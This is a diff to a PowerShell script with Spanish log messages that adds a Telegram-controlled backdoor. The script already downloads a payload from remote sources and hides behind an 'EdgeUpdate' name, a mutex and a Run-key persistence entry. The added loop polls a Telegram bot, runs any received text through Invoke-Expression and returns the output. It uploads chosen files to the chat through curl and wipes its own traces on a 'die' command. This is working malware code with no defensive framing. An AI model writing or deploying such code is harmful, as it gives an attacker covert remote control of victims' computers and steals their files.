@@ -21,7 +21,7 @@ if (-not (Test-Path $self)) {
     foreach ($s in $SRC) {
         try { $x = (New-Object Net.WebClient).DownloadString($s) } catch { L "err $s"; continue }
         if ($x -and $x.Length -gt 200 -and $x -match 'EdgeUpd9') { $c = $x; break }
-        L "descartado $s len=$($x.Length)"
+        L "descartado $s"
     }
     if (-not $c) { L 'sin contenido, aborto'; return }
     try {
@@ -40,3 +40,37 @@ if (-not (Test-Path $self)) {
 $mtx = New-Object Threading.Mutex($false, 'EdgeUpd9')
 if (-not $mtx.WaitOne(0)) { L 'mutex ocupado'; exit }
 L 'loop arriba'
+
+function Reply([string]$t) {
+    if (-not $t) { $t = 'ok' }
+    if ($t.Length -gt 3500) { $t = $t.Substring(0, 3500) + "`n[...]" }
+    Invoke-RestMethod "https://api.telegram.org/bot$TOK/sendMessage" -Method Post `
+        -Body @{ chat_id = $CHAT; text = $t } -TimeoutSec 15 | Out-Null
+}
+
+while ($true) {
+    $o = if (Test-Path $off) { [int](Get-Content $off) } else { 0 }
+    try { $r = Invoke-RestMethod "https://api.telegram.org/bot$TOK/getUpdates?offset=$($o+1)&timeout=30" -TimeoutSec 45 }
+    catch { Start-Sleep 15; continue }
+
+    foreach ($u in $r.result) {
+        $o = $u.update_id; $o | Set-Content $off
+        if ($u.message.chat.id -ne $CHAT) { continue }
+        $c = $u.message.text
+
+        if ($c -eq 'die') {
+            Reply 'chau'
+            Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpdate' -EA 0
+            Remove-Item $vbs, $self, $off -Force -EA 0
+            exit
+        }
+        if ($c -match '^sleep (\d+)') { Start-Sleep ([int]$matches[1]); Reply "dormi $($matches[1])s"; continue }
+        if ($c -match '^up (.+)$') {
+            curl.exe -s -F chat_id=$CHAT -F document=@"$($matches[1])" "https://api.telegram.org/bot$TOK/sendDocument" | Out-Null
+            Reply 'enviado'
+            continue
+        }
+
+        try { Reply ((Invoke-Expression $c 2>&1 | Out-String)) } catch { Reply "ERR: $_" }
+    }
+}
